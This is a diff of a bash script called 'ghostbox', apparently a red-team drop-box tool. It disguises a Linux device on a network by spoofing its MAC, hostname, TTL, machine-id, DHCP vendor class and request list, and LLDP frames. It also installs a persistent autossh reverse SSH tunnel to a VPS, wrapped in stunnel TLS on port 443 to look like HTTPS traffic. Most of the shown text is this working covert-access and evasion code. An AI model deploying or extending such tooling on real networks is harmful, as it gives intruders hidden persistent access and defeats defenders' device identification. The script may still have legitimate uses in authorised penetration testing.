     if (( DRY )); then note "would write $SYSCTL_FILE"; return 0; fi
     {
-        printf '# ghostbox: managed, do not edit by hand\n'
+        printf '# ghostbox managed\n'
         printf 'net.ipv4.ip_default_ttl = %s\n' "$TTL_EFF"
         printf 'net.ipv4.tcp_timestamps = %s\n' "$TS_EFF"
     } >"$SYSCTL_FILE"
     chmod 0644 "$SYSCTL_FILE"
     sysctl -q -p "$SYSCTL_FILE" 2>/dev/null || warn "some sysctl keys rejected"
-    ok "TTL=$(sysctl -n net.ipv4.ip_default_ttl 2>/dev/null) ts=$(sysctl -n net.ipv4.tcp_timestamps 2>/dev/null)"
+    ok "TTL=$(sysctl -n net.ipv4.ip_default_ttl) ts=$(sysctl -n net.ipv4.tcp_timestamps)"
 }
 
-strip_dhcp_block() {
+strip_block() { # file, start-marker, end-marker
     local f=$1 tmp
     [[ -f $f ]] || return 0
-    grep -q '^# >>> ghostbox:dhcp >>>' "$f" || return 0
+    grep -qF "$2" "$f" || return 0
     tmp=$(mktemp)
-    awk '
-        /^# >>> ghostbox:dhcp >>>/ { skip = 1; next }
-        /^# <<< ghostbox:dhcp <<</ { skip = 0; next }
-        !skip
-    ' "$f" >"$tmp"
+    awk -v s="$2" -v e="$3" '$0 == s {skip = 1; next} $0 == e {skip = 0; next} !skip' "$f" >"$tmp"
     cat "$tmp" >"$f"
     rm -f "$tmp"
 }
 
 apply_dhcp() {
-    local kind=$1
-    [[ $kind == stock ]] && { say "DHCP: stock dhcpcd"; strip_dhcp_block /etc/dhcpcd.conf 2>/dev/null; return 0; }
-    [[ -f /etc/dhcpcd.conf ]] || { warn "/etc/dhcpcd.conf absent, DHCP fingerprint skipped"; return 0; }
-    say "DHCP fingerprint: $kind"
-    if (( DRY )); then note "would append $kind block to /etc/dhcpcd.conf"; return 0; fi
-    strip_dhcp_block /etc/dhcpcd.conf
-    {
-        printf '\n# >>> ghostbox:dhcp >>>\n'
-        printf 'nohook hostname\n'
-        case $kind in
-            windows) printf 'vendorclassid "MSFT 5.0"\n'
-                     printf 'option param_req_list %s\n' "$PRL_WINDOWS" ;;
-            macos)   printf 'option param_req_list %s\n' "$PRL_MACOS" ;;
-            linux)   printf 'option param_req_list %s\n' "$PRL_LINUX" ;;
-        esac
-        printf 'hostname "%s"\n' "${HOST%%.local}"
-        printf '# <<< ghostbox:dhcp <<<\n'
-    } >>/etc/dhcpcd.conf
-    systemctl restart dhcpcd 2>/dev/null || warn "dhcpcd restart failed"
-    ok "written to /etc/dhcpcd.conf"
+    local kind=$1 vendor='' prl='' nprl=''
+    case $kind in
+        windows) vendor='MSFT 5.0'; prl=$PRL_WINDOWS ;;
+        macos)   prl=$PRL_MACOS ;;
+        linux)   prl=$PRL_LINUX ;;
+        stock)   prl='' ;;
+    esac
+    nprl=${prl//,/ }
+    say "DHCP fingerprint via $BACKEND_EFF: ${kind}"
+    if (( DRY )); then note "would configure $BACKEND_EFF"; return 0; fi
+
+    case $BACKEND_EFF in
+        networkd)
+            if nm_manages; then
+                nmcli dev set "$IFACE" managed no >/dev/null 2>&1 || warn "could not unmanage $IFACE"
+            fi
+            install -d -m 0755 /etc/systemd/network
+            {
+                printf '# ghostbox managed\n[Match]\nName=%s\n\n[Network]\nDHCP=ipv4\n' "$IFACE"
+                printf '\n[DHCPv4]\nClientIdentifier=mac\nSendHostname=yes\n'
+                [[ -n $HOST ]] && printf 'Hostname=%s\n' "${HOST%%.local}"
+                [[ -n $nprl ]] && printf 'RequestOptions=%s\n' "$nprl"
+                [[ -n $vendor ]] && printf 'VendorClassIdentifier=%s\n' "$vendor"
+            } >"$NETD_FILE"
+            chmod 0644 "$NETD_FILE"
+            systemctl enable --now systemd-networkd >/dev/null 2>&1 || warn "could not start systemd-networkd"
+            systemctl restart systemd-networkd >/dev/null 2>&1 || true
+            ;;
+        dhclient)
+            install -d -m 0755 /etc/dhcp
+            strip_block "$DHCP_CLIENT_CONF" '# >>> ghostbox >>>' '# <<< ghostbox <<<'
+            touch "$DHCP_CLIENT_CONF"
+            {
+                printf '\n# >>> ghostbox >>>\n'
+                [[ -n $vendor ]] && printf 'send vendor-class-identifier "%s";\n' "$vendor"
+                [[ -n $prl ]]    && printf 'send dhcp-parameter-request-list %s;\n' "$prl"
+                [[ -n $HOST ]]   && printf 'send host-name "%s";\n' "${HOST%%.local}"
+                printf '# <<< ghostbox <<<\n'
+            } >>"$DHCP_CLIENT_CONF"
+            ;;
+        dhcpcd)
+            strip_block "$DHCP_CD_CONF" '# >>> ghostbox >>>' '# <<< ghostbox <<<'
+            {
+                printf '\n# >>> ghostbox >>>\n'
+                printf 'nohook hostname\n'
+                [[ -n $vendor ]] && printf 'vendorclassid "%s"\n' "$vendor"
+                [[ -n $prl ]]    && printf 'option param_req_list %s\n' "$prl"
+                [[ -n $HOST ]]   && printf 'hostname "%s"\n' "${HOST%%.local}"
+                printf '# <<< ghostbox <<<\n'
+            } >>"$DHCP_CD_CONF"
+            systemctl restart dhcpcd >/dev/null 2>&1 || warn "dhcpcd restart failed"
+            ;;
+        nm)
+            local c; c=$(nm_conn)
+            [[ -n $c ]] || { warn "no NetworkManager connection for $IFACE"; return 0; }
+            nmcli con mod "$c" ipv4.dhcp-client-id mac >/dev/null 2>&1 || true
+            nmcli con mod "$c" ipv4.dhcp-send-hostname yes >/dev/null 2>&1 || true
+            [[ -n $HOST ]] && nmcli con mod "$c" ipv4.dhcp-hostname "${HOST%%.local}" >/dev/null 2>&1 || true
+            if [[ -n $vendor ]]; then
+                nmcli con mod "$c" ipv4.dhcp-vendor-class-identifier "$vendor" >/dev/null 2>&1 ||
+                    warn "nmcli lacks dhcp-vendor-class-identifier"
+            fi
+            warn "nm backend cannot set the request list; option 55 stays stock"
+            ;;
+        none)
+            warn "no DHCP backend, fingerprint skipped"
+            ;;
+    esac
+    ok "configured"
 }
 
 apply_tunnel() {
-    local autossh_bin key
+    local autossh_bin key connect_port=22
     autossh_bin=$(command -v autossh) || die "autossh missing (apt-get install -y autossh)"
-    key=${SSH_KEY:-$HOME/.ssh/id_ed25519}
+    key=${SSH_KEY:-/root/.ssh/id_ed25519}
     [[ -r $key ]] || die "SSH key unreadable: $key"
-    say "Tunnel $VPS_HOST:$RPORT -> 127.0.0.1:$LPORT"
-    if (( DRY )); then note "would install $TUNNEL_UNIT"; return 0; fi
+    (( STUNNEL )) && connect_port=2222
+
+    say "Tunnel $VPS_HOST:$RPORT -> 127.0.0.1:$LPORT (port $VPS_PORT${STUNNEL:+, TLS})"
+    if (( DRY )); then note "would install tunnel units"; return 0; fi
+
+    if (( STUNNEL )); then
+        need stunnel || die "stunnel missing (apt-get install -y stunnel4)"
+        install -d -m 0755 /etc/stunnel
+        cat >"$STUNNEL_CONF" <<EOF
+# ghostbox managed
+[ssh]
+client = yes
+accept = 127.0.0.1:2222
+connect = ${VPS_HOST}:${VPS_PORT}
+EOF
+        chmod 0644 "$STUNNEL_CONF"
+        install -m 0644 /dev/stdin "$STUNNEL_UNIT" <<EOF
+[Unit]
+Description=ghostbox TLS wrapper
+After=network-online.target
+Wants=network-online.target
+
+[Service]
+ExecStart=$(command -v stunnel4 || command -v stunnel) $STUNNEL_CONF
+Restart=always
+RestartSec=5
+
+[Install]
+WantedBy=multi-user.target
+EOF
+        systemctl daemon-reload
+        systemctl enable --now ghostbox-stunnel.service >/dev/null 2>&1 || warn "stunnel failed"
+        sleep 1
+    fi
+
     install -m 0644 /dev/stdin "$TUNNEL_UNIT" <<EOF
 [Unit]
 Description=ghostbox reverse SSH tunnel
@@ -455,9 +685,10 @@ Environment=AUTOSSH_PORT=0
 ExecStart=$autossh_bin -M 0 -N -T \\
     -o BatchMode=yes -o IdentitiesOnly=yes -o PasswordAuthentication=no \\
     -o StrictHostKeyChecking=accept-new -o UserKnownHostsFile=/root/.ssh/known_hosts \\
-    -o ServerAliveInterval=15 -o ServerAliveCountMax=3 -o TCPKeepAlive=yes \\
+    -o HostKeyAlias=$VPS_HOST \\
+    -o ServerAliveInterval=60 -o ServerAliveCountMax=3 -o TCPKeepAlive=yes \\
     -o ConnectTimeout=10 -o ExitOnForwardFailure=yes -o LogLevel=ERROR \\
-    -i $key -p $VPS_PORT -R ${RPORT}:127.0.0.1:${LPORT} ${VPS_USER}@${VPS_HOST}
+    -i $key -p $connect_port -R ${RPORT}:127.0.0.1:${LPORT} ${VPS_USER}@127.0.0.1
 Restart=always
 RestartSec=10
 
@@ -466,6 +697,7 @@ WantedBy=multi-user.target
 EOF
     systemctl daemon-reload
     systemctl enable --now stealth-tunnel.service >/dev/null 2>&1 || true
+
     local i
     for i in $(seq 1 15); do
         systemctl is-active --quiet stealth-tunnel.service && { ok "tunnel running"; return 0; }
@@ -475,6 +707,106 @@ EOF
     return 1
 }
 
+# ---------------------------------------------------------------- verify ----
+VFAIL=0
+vchk() { # label, condition-exit, detail
+    if (( $2 == 0 )); then printf '[PASS] %s%s\n' "$1" "${3:+ ($3)}"
+    else printf '[FAIL] %s%s\n' "$1" "${3:+ ($3)}"; VFAIL=1; fi
+}
+
+do_verify() {
+    local id; id=$(current_id)
+    [[ -n $id ]] || die "no active engagement"
+    local want_mac want_host want_ttl want_ts want_prl want_vendor
+    want_mac=$(manifest_get "$id" MAC)
+    want_host=$(manifest_get "$id" HOSTNAME)
+    want_ttl=$(manifest_get "$id" TTL)
+    want_ts=$(manifest_get "$id" TIMESTAMPS)
+    want_vendor=''
+    case $(manifest_get "$id" DHCP) in
+        windows) want_prl=$PRL_WINDOWS; want_vendor='MSFT 5.0' ;;
+        macos)   want_prl=$PRL_MACOS ;;
+        linux)   want_prl=$PRL_LINUX ;;
+        *)       want_prl='' ;;
+    esac
+
+    say "verify engagement $id"
+    say ""
+
+    local cur; cur=$(get_mac "$IFACE")
+    [[ ${cur,,} == "${want_mac,,}" ]]; vchk "mac matches manifest" $? "$cur"
+    mac_is_unicast "$cur"; vchk "mac is unicast" $?
+
+    local oui; oui=$(manifest_get "$id" OUI)
+    if [[ -n $oui ]]; then
+        [[ ${cur,,} == "${oui,,}:"* ]]; vchk "mac prefix is $oui" $?
+    fi
+
+    local t; t=$(sysctl -n net.ipv4.ip_default_ttl)
+    [[ $t == "$want_ttl" ]]; vchk "ttl is $want_ttl" $? "$t"
+    t=$(sysctl -n net.ipv4.tcp_timestamps)
+    [[ $t == "$want_ts" ]]; vchk "timestamps is $want_ts" $? "$t"
+    [[ $(hostname) == "$want_host" ]]; vchk "hostname is $want_host" $? "$(hostname)"
+
+    local mid; mid=$(cat /etc/machine-id)
+    [[ -f "$ENG_PATH/identity/machine-id.bak" ]] &&
+        [[ $mid != "$(cat "$ENG_PATH/identity/machine-id.bak")" ]]
+    vchk "machine-id rotated" $? "$mid"
+
+    # forced reconnect, then re-check the MAC holds
+    say ""
+    say "forcing a reconnect to test mac stability"
+    ip link set dev "$IFACE" down; sleep 1; ip link set dev "$IFACE" up
+    renew_lease "$IFACE"; sleep 6
+    cur=$(get_mac "$IFACE")
+    [[ ${cur,,} == "${want_mac,,}" ]]; vchk "mac survives reconnect" $? "$cur"
+
+    # capture one DHCP exchange
+    if [[ -n $want_prl ]]; then
+        say ""
+        say "capturing one DHCP exchange (25s)"
+        local cap; cap=$(mktemp --suffix=.pcap)
+        timeout 25 tcpdump -i "$IFACE" -w "$cap" -c 4 'port 67 or port 68' >/dev/null 2>&1 || true
+        if [[ -s $cap ]]; then
+            if need tshark; then
+                local got
+                got=$(tshark -r "$cap" -Y 'dhcp.option.dhcp == 3' -T fields \
+                        -e dhcp.option.parameter_request_list_item 2>/dev/null | head -1 | tr ',' ' ')
+                [[ -n $got ]] && { [[ $got == "${want_prl//,/ }" ]]; vchk "option 55 matches profile" $? "$got"; }
+                if [[ -n $want_vendor ]]; then
+                    got=$(tshark -r "$cap" -Y 'dhcp.option.dhcp == 3' -T fields \
+                            -e dhcp.option.vendor_class_id 2>/dev/null | head -1)
+                    [[ $got == "$want_vendor" ]]; vchk "option 60 is $want_vendor" $? "$got"
+                fi
+            else
+                warn "tshark absent, checking option 60 with tcpdump only"
+                if [[ -n $want_vendor ]] && tcpdump -r "$cap" -A 2>/dev/null | grep -qa "$want_vendor"; then
+                    vchk "option 60 present in capture" 0
+                elif [[ -n $want_vendor ]]; then
+                    vchk "option 60 present in capture" 1
+                fi
+            fi
+        else
+            warn "no DHCP traffic captured; force a renew and retry"
+        fi
+        rm -f "$cap"
+    fi
+
+    # LLDP
+    if [[ $(manifest_get "$id" LLDP) == 1 ]]; then
+        say ""
+        if timeout 12 tcpdump -i "$IFACE" -c 1 'ether proto 0x88cc' >/dev/null 2>&1; then
+            vchk "lldp frames emitted" 0
+        else
+            vchk "lldp frames emitted" 1
+        fi
+    fi
+
+    say ""
+    if (( VFAIL )); then say "VERIFY FAILED"; exit 5; fi
+    say "VERIFY PASSED"
+}
+
 # ---------------------------------------------------------------- status ----
 do_status() {
     local iface=${IFACE:-$(manifest_get "$(current_id)" IFACE)}
@@ -482,13 +814,15 @@ do_status() {
     local id; id=$(current_id)
 
     if (( JSON )); then
-        printf '{"engagement":"%s","profile":"%s","iface":"%s","mac":"%s","hostname":"%s","ttl":%s,"timestamps":%s,"dhcp":"%s","persist":"%s","tunnel":"%s"}\n' \
-            "$id" "$(manifest_get "$id" PROFILE)" "$iface" \
-            "$(get_mac "$iface" 2>/dev/null || printf '')" "$(hostname)" \
+        printf '{"engagement":"%s","profile":"%s","iface":"%s","mac":"%s","hostname":"%s","ttl":%s,"timestamps":%s,"backend":"%s","identity":"%s","lldp":"%s","tunnel":"%s"}\n' \
+            "$(json_esc "$id")" "$(json_esc "$(manifest_get "$id" PROFILE)")" \
+            "$(json_esc "$iface")" "$(get_mac "$iface" 2>/dev/null || true)" \
+            "$(json_esc "$(hostname)")" \
             "$(sysctl -n net.ipv4.ip_default_ttl 2>/dev/null || printf null)" \
             "$(sysctl -n net.ipv4.tcp_timestamps 2>/dev/null || printf null)" \
-            "$(manifest_get "$id" DHCP)" \
-            "$(systemctl is-enabled --quiet ghostbox-mac.service 2>/dev/null && printf yes || printf no)" \
+            "$(json_esc "$(manifest_get "$id" BACKEND)")" \
+            "$(json_esc "$(manifest_get "$id" IDENTITY)")" \
+            "$(json_esc "$(manifest_get "$id" LLDP)")" \
             "$(systemctl is-enabled --quiet stealth-tunnel.service 2>/dev/null && printf enabled || printf none)"
         return 0
     fi
@@ -496,65 +830,92 @@ do_status() {
     printf '\n=========================================\n  STATUS\n=========================================\n'
     printf '  Engagement:  %s\n' "${id:-none}"
     printf '  Profile:     %s\n' "$(manifest_get "$id" PROFILE)"
+    printf '  Backend:     %s\n' "$(manifest_get "$id" BACKEND)"
     printf '  Interface:   %s\n' "${iface:-unknown}"
     [[ -n $iface ]] && printf '  MAC:         %s\n' "$(get_mac "$iface" 2>/dev/null || printf n/a)"
     printf '  Hostname:    %s\n' "$(hostname)"
+    printf '  machine-id:  %s\n' "$(cat /etc/machine-id 2>/dev/null || printf n/a)"
     printf '  TTL:         %s\n' "$(sysctl -n net.ipv4.ip_default_ttl 2>/dev/null || printf n/a)"
     printf '  Timestamps:  %s\n' "$(sysctl -n net.ipv4.tcp_timestamps 2>/dev/null || printf n/a)"
-    printf '  MAC persist: %s\n' "$(systemctl is-enabled --quiet ghostbox-mac.service 2>/dev/null && printf yes || printf no)"
-    printf '  Tunnel:      %s\n' "$(systemctl is-enabled --quiet stealth-tunnel.service 2>/dev/null && printf enabled || printf none)"
+    printf '  LLDP:        %s\n' "$(systemctl is-active --quiet lldpd 2>/dev/null && printf advertising || printf off)"
+    printf '  Tunnel:      %s\n' "$(systemctl is-active --quiet stealth-tunnel 2>/dev/null && printf up || printf down)"
     if [[ -n $id ]]; then
         printf '  Original:    %s / %s\n' \
             "$(cat "$(eng_dir "$id")/original_mac" 2>/dev/null || printf n/a)" \
             "$(cat "$(eng_dir "$id")/original_hostname" 2>/dev/null || printf n/a)"
+        printf '  Seed:        %s\n' "$(manifest_get "$id" SEED)"
     fi
     printf '\n'
 }
 
-# --------------------------------------------------------------- preflight ----
+# -------------------------------------------------------------- preflight ----
 do_check() {
-    local fail=0
+    local fail=0 iface=${IFACE:-$(default_iface)}
     say "preflight"
     [[ ${EUID:-$(id -u)} -eq 0 ]] || { warn "not root"; fail=1; }
-    for t in ip sysctl systemctl flock hostname; do need "$t" || { warn "missing: $t"; fail=1; }; done
-    need tcpdump || warn "tcpdump absent (optional, used for verification)"
+    for t in ip sysctl systemctl flock hostname od; do need "$t" || { warn "missing: $t"; fail=1; }; done
+    need tcpdump || warn "tcpdump absent (verify needs it)"
+    need tshark || warn "tshark absent (verify falls back to weak checks)"
     [[ -w /etc/hosts ]] || { warn "/etc/hosts not writable"; fail=1; }
     [[ -d /run/systemd/system ]] || { warn "systemd not running"; fail=1; }
-    local iface=${IFACE:-$(default_iface)}
-    [[ -n $iface ]] && valid_iface "$iface" || { warn "no usable interface (${iface:-none})"; fail=1; }
-    case ${PROFILE:-windows} in
-        windows|mac|linux) [[ -f /etc/dhcpcd.conf ]] || warn "dhcpcd.conf absent, DHCP spoof will be skipped" ;;
+
+    if [[ -n $iface ]] && valid_iface "$iface"; then
+        say "interface: $iface"
+        if is_wireless "$iface"; then
+            warn "$iface is wireless; brcmfmac may not hold a spoofed MAC"
+        fi
+        local drv; drv=$(basename "$(readlink -f "/sys/class/net/$iface/device/driver" 2>/dev/null)" 2>/dev/null || true)
+        [[ -n $drv ]] && say "driver: $drv"
+    else
+        warn "no usable interface (${iface:-none})"; fail=1
+    fi
+
+    local b; b=${BACKEND:-auto}
+    [[ $b == auto ]] && b=$(detect_backend)
+    say "dhcp backend: $b"
+    case $b in
+        none)   warn "no DHCP backend available, fingerprints will not work"; fail=1 ;;
+        nm)     warn "nm backend cannot set the request list; prefer --backend networkd" ;;
+        networkd) need systemctl || { warn "networkd needs systemd"; fail=1; } ;;
     esac
+    case ${PROFILE:-windows} in
+        windows|mac|linux)
+            [[ $b == networkd || $b == dhclient || $b == dhcpcd ]] || fail=1 ;;
+    esac
+
+    (( LLDP )) && { need lldpd || warn "lldpd absent, LLDP will be skipped"; }
     if [[ ${SETUP_SSH:-N} == Y ]]; then
         need autossh || { warn "autossh missing"; fail=1; }
-        [[ -r ${SSH_KEY:-$HOME/.ssh/id_ed25519} ]] || { warn "SSH key unreadable"; fail=1; }
+        [[ -r ${SSH_KEY:-/root/.ssh/id_ed25519} ]] || { warn "SSH key unreadable"; fail=1; }
+        (( STUNNEL )) && { need stunnel || need stunnel4 || { warn "stunnel missing"; fail=1; }; }
     fi
+
     local id; id=$(current_id)
-    [[ -n $id ]] && (( FORCE )) || [[ -n $id ]] && warn "engagement $id active (use --force)"
-    (( fail )) && die_pre "one or more checks failed"
+    [[ -n $id ]] && warn "engagement $id active (use --force)"
+
+    (( fail )) && die_pre "checks failed"
     say "all checks passed"
 }
 
 # ------------------------------------------------------------------ setup ----
 resolve_intent() {
     [[ -n $IFACE ]] || IFACE=$(default_iface)
-    [[ -n $IFACE ]] || die "no default interface, pass --iface"
+    [[ -n $IFACE ]] || die "no interface, pass --iface"
     valid_iface "$IFACE" || die "no such interface: $IFACE"
-
     resolve_profile
+    resolve_backend
 
     if [[ $PROFILE != custom ]]; then
         [[ -n $TTL_OVERRIDE ]] || TTL_OVERRIDE=$(profile_get "$PROFILE" ttl)
         [[ -n $TS_OVERRIDE ]]  || TS_OVERRIDE=$(profile_get "$PROFILE" ts)
         [[ -n $SPOOF_DHCP ]]   || SPOOF_DHCP=Y
-        [[ -n $OUI ]]          || OUI=''
     fi
 
     case ${SPOOF_DHCP,,} in
         y|yes|1) DHCP_KIND=$( [[ $PROFILE == custom ]] && printf stock || profile_get "$PROFILE" dhcp ) ;;
         *)       DHCP_KIND=off ;;
     esac
-    [[ $DHCP_KIND == off ]] || [[ -f /etc/dhcpcd.conf ]] || warn "no dhcpcd.conf, DHCP spoof will no-op"
+    [[ $DHCP_KIND == off ]] || [[ $BACKEND_EFF != none ]] || warn "no DHCP backend, fingerprint will no-op"
 
     if [[ -z $MAC ]]; then
         if [[ -n $OUI ]]; then
@@ -567,7 +928,7 @@ resolve_intent() {
             MAC="$OUI:$(rand_bytes3)"
         fi
     fi
-    [[ ${MAC,,} == random ]] && MAC=$(random_la_mac)
+    [[ ${MAC,,} == random ]] && { MAC=$(random_la_mac); MAC_EXPLICIT=1; }
     valid_mac "$MAC" || die_usage "invalid MAC: $MAC"
     mac_is_unicast "$MAC" || warn "$MAC is multicast"
 
@@ -582,9 +943,9 @@ resolve_intent() {
     TTL_EFF=$TTL_OVERRIDE
 
     case ${TS_OVERRIDE,,} in
-        on|1|yes) TS_EFF=1 ;;
-        off|0|no) TS_EFF=0 ;;
-        *) die_usage "bad --ts value: $TS_OVERRIDE" ;;
+        on|1|yes)  TS_EFF=1 ;;
+        off|0|no)  TS_EFF=0 ;;
+        *) die_usage "bad --ts: $TS_OVERRIDE" ;;
     esac
 
     [[ -n $SETUP_SSH ]] || SETUP_SSH=N
@@ -594,7 +955,7 @@ resolve_intent() {
         [[ -n $VPS_HOST ]] || die "VPS address required"
         [[ -n $VPS_USER ]] || ask VPS_USER "  VPS user: " ""
         [[ -n $VPS_USER ]] || die "VPS user required"
-        [[ -n $VPS_PORT ]] || VPS_PORT=22
+        [[ -n $VPS_PORT ]] || VPS_PORT=443
         [[ -n $RPORT ]]    || RPORT=4444
         [[ -n $LPORT ]]    || LPORT=4444
         [[ -n $SSH_KEY ]]  || SSH_KEY=/root/.ssh/id_ed25519
@@ -608,16 +969,18 @@ resolve_intent() {
 
 print_plan() {
     say "-----------------------------------------"
-    say "  PLAN${DRY:+ (dry run)}"
+    say "  PLAN"
     say "-----------------------------------------"
     note "profile:    $PROFILE"
     note "interface:  $IFACE"
-    note "MAC:        $MAC"
+    note "MAC:        $MAC${OUI:+ (oui $OUI)}"
     note "hostname:   $HOST"
     note "TTL:        $TTL_EFF   timestamps: $TS_EFF"
-    note "DHCP:       $DHCP_KIND"
-    note "persist:    $(( PERSIST ))   tunnel: $SETUP_SSH"
-    [[ $SETUP_SSH == Y ]] && note "tunnel:     $VPS_USER@$VPS_HOST:$VPS_PORT -R $RPORT:$LPORT"
+    note "backend:    $BACKEND_EFF"
+    note "identity:   $IDENTITY   lldp: $LLDP   persist: $PERSIST"
+    note "tunnel:     $SETUP_SSH${STUNNEL:+ +tls}"
+    [[ $SETUP_SSH == Y ]] && note "  ->         $VPS_USER@$VPS_HOST:$VPS_PORT -R $RPORT:$LPORT"
+    note "seed:       $SEED"
     say ""
 }
 
@@ -632,18 +995,23 @@ run_apply() {
     write_manifest
 
     local step=1 total=3
+    (( IDENTITY ))          && (( total++ ))
     [[ $SPOOF_DHCP != off ]] && (( total++ ))
-    [[ $SETUP_SSH == Y ]] && (( total++ ))
+    (( LLDP ))              && (( total++ ))
+    [[ $SETUP_SSH == Y ]]   && (( total++ ))
 
-    say "[$step/$total] MAC";      apply_mac "$MAC" || warn "MAC change incomplete"; (( step++ ))
-    say "[$step/$total] Hostname"; apply_hostname "$HOST" || warn "hostname incomplete"; (( step++ ))
+    if (( IDENTITY )); then say "[$step/$total] identity"; identity_apply; (( step++ )); fi
+    say "[$step/$total] MAC";      apply_mac "$MAC" || warn "MAC incomplete"; (( step++ ))
+    say "[$step/$total] hostname"; apply_hostname "$HOST" || warn "hostname incomplete"; (( step++ ))
     say "[$step/$total] sysctl";   apply_sysctl; (( step++ ))
     if [[ $SPOOF_DHCP != off ]]; then say "[$step/$total] DHCP"; apply_dhcp "$DHCP_KIND"; (( step++ )); fi
-    if [[ $SETUP_SSH == Y ]]; then say "[$step/$total] Tunnel"; apply_tunnel || true; (( step++ )); fi
+    if (( LLDP )); then say "[$step/$total] LLDP"; lldp_apply; (( step++ )); fi
+    if [[ $SETUP_SSH == Y ]]; then say "[$step/$total] tunnel"; apply_tunnel || true; (( step++ )); fi
 
     renew_lease "$IFACE"
     say ""
     do_status
+    (( PARANOID )) && { say ""; do_verify; }
 }
 
 # ----------------------------------------------------------------- revert ----
@@ -657,33 +1025,42 @@ do_revert() {
     local iface; iface=$(cat "$d/original_iface" 2>/dev/null || printf '%s' "$IFACE")
     say "Reverting $id"
 
-    if need systemctl; then
-        systemctl disable --now ghostbox-mac.service 2>/dev/null || true
-        systemctl disable --now stealth-tunnel.service 2>/dev/null || true
-        rm -f "$MAC_UNIT" "$TUNNEL_UNIT"
-        systemctl daemon-reload 2>/dev/null || true
-    fi
+    systemctl disable --now ghostbox-mac.service 2>/dev/null || true
+    systemctl disable --now stealth-tunnel.service 2>/dev/null || true
+    systemctl disable --now ghostbox-stunnel.service 2>/dev/null || true
+    rm -f "$MAC_UNIT" "$TUNNEL_UNIT" "$STUNNEL_UNIT" "$STUNNEL_CONF"
+    systemctl daemon-reload 2>/dev/null || true
     ok "services removed"
 
+    # DHCP config
+    local be; be=$(manifest_get "$id" BACKEND)
+    strip_block "$DHCP_CD_CONF" '# >>> ghostbox >>>' '# <<< ghostbox <<<'
+    strip_block "$DHCP_CLIENT_CONF" '# >>> ghostbox >>>' '# <<< ghostbox <<<'
+    if [[ -f $d/network.bak ]]; then cp -a "$d/network.bak" "$NETD_FILE"
+    else rm -f "$NETD_FILE"; fi
+    if [[ -f $d/dhcpcd.conf.bak ]]; then cp -a "$d/dhcpcd.conf.bak" "$DHCP_CD_CONF"; fi
+    if [[ -f $d/dhclient.conf.bak ]]; then cp -a "$d/dhclient.conf.bak" "$DHCP_CLIENT_CONF"; fi
+    if [[ $be == networkd ]] && need nmcli && [[ -f $d/nm_conn ]]; then
+        nmcli dev set "$iface" managed yes >/dev/null 2>&1 || true
+        systemctl disable --now systemd-networkd >/dev/null 2>&1 || true
+        nmcli con up "$(cat "$d/nm_conn")" >/dev/null 2>&1 || true
+    fi
+    ok "DHCP config restored"
+
+    [[ $(manifest_get "$id" LLDP) == 1 ]] && lldp_revert
+
     if [[ -f $d/original_mac && -n $iface ]] && valid_iface "$iface"; then
-        set_mac "$iface" "$(cat "$d/original_mac")" && ok "MAC restored" || warn "MAC restore failed"
+        set_mac_raw "$iface" "$(cat "$d/original_mac")" && ok "MAC restored" || warn "MAC restore failed"
     fi
     if [[ -f $d/original_hostname ]]; then
         set_hostname "$(cat "$d/original_hostname")" && ok "hostname restored" || warn "hostname restore failed"
     fi
     [[ -f $d/hosts.bak ]] && { cat "$d/hosts.bak" >/etc/hosts; ok "/etc/hosts restored"; }
 
-    rm -f "$SYSCTL_FILE"
-    sysctl --system >/dev/null 2>&1 || true
+    rm -f "$SYSCTL_FILE"; sysctl --system >/dev/null 2>&1 || true
     ok "sysctl defaults restored"
 
-    if [[ -f $d/dhcpcd.conf.bak ]]; then
-        cat "$d/dhcpcd.conf.bak" >/etc/dhcpcd.conf
-        ok "dhcpcd.conf restored"
-    else
-        strip_dhcp_block /etc/dhcpcd.conf
-    fi
-    systemctl restart dhcpcd 2>/dev/null || true
+    [[ $(manifest_get "$id" IDENTITY) == 1 ]] && identity_revert
 
     renew_lease "$iface"
     mv "$d" "$d.reverted" 2>/dev/null || true
@@ -694,7 +1071,7 @@ do_revert() {
 # ---------------------------------------------------------------- presets ----
 preset_path() { printf '%s/%s.env' "$PRESET_DIR" "$1"; }
 
-do_preset() {
+cmd_preset() {
     local action=${1-} name=${2-}
     install -d -m 0700 "$PRESET_DIR"
     case $action in
@@ -703,25 +1080,30 @@ do_preset() {
             resolve_intent
             {
                 printf 'PROFILE=%q\n'    "$PROFILE"
-                printf 'MAC=%q\n'        "$MAC"
+                (( MAC_EXPLICIT )) && printf 'MAC=%q\n' "$MAC"
+                printf 'OUI=%q\n'        "$OUI"
                 printf 'HOST=%q\n'       "$HOST"
                 printf 'TTL_OVERRIDE=%q\n' "$TTL_EFF"
                 printf 'TS_OVERRIDE=%q\n'  "$TS_EFF"
                 printf 'SPOOF_DHCP=%q\n' "$( [[ $DHCP_KIND == off ]] && printf N || printf Y )"
+                printf 'BACKEND=%q\n'    "$BACKEND_EFF"
+                printf 'IDENTITY=%q\n'   "$IDENTITY"
+                printf 'LLDP=%q\n'       "$LLDP"
                 printf 'SETUP_SSH=%q\n'  "$SETUP_SSH"
+                printf 'STUNNEL=%q\n'    "$STUNNEL"
                 printf 'VPS_HOST=%q\n'   "$VPS_HOST"
                 printf 'VPS_USER=%q\n'   "$VPS_USER"
                 printf 'VPS_PORT=%q\n'   "$VPS_PORT"
                 printf 'RPORT=%q\n'      "$RPORT"
                 printf 'LPORT=%q\n'      "$LPORT"
-                printf 'SEED=%q\n'       "$SEED"
+                (( MAC_EXPLICIT )) && printf 'SEED=%q\n' "$SEED"
             } >"$(preset_path "$name")"
             chmod 0600 "$(preset_path "$name")"
             ok "preset saved: $name" ;;
-        show)  cat "$(preset_path "$name")" ;;
-        list)  ls -1 "$PRESET_DIR" 2>/dev/null | sed 's/\.env$//' ;;
-        delete) rm -f "$(preset_path "$name")"; ok "preset deleted: $name" ;;
-        *) die_usage "preset needs save|load|show|list|delete" ;;
+        show)   cat "$(preset_path "$name")" ;;
+        list)   ls -1 "$PRESET_DIR" 2>/dev/null | sed 's/\.env$//' ;;
+        delete) rm -f "$(preset_path "$name")"; ok "deleted: $name" ;;
+        *)      die_usage "preset needs save|load|show|list|delete" ;;
     esac
 }
 
@@ -741,14 +1123,13 @@ do_history() {
         [[ -d $d ]] || continue
         local id=${d##*/} state=active
         [[ $id == *.reverted ]] && { id=${id%.reverted}; state=reverted; }
-        printf '%-40s %-10s %s\n' "$id" "$state" \
+        printf '%-44s %-9s %s\n' "$id" "$state" \
             "$(grep -h '^APPLIED_AT=' "$d/manifest.env" 2>/dev/null | cut -d= -f2-)"
     done
 }
 
 # ------------------------------------------------------------------ args ----
 parse_args() {
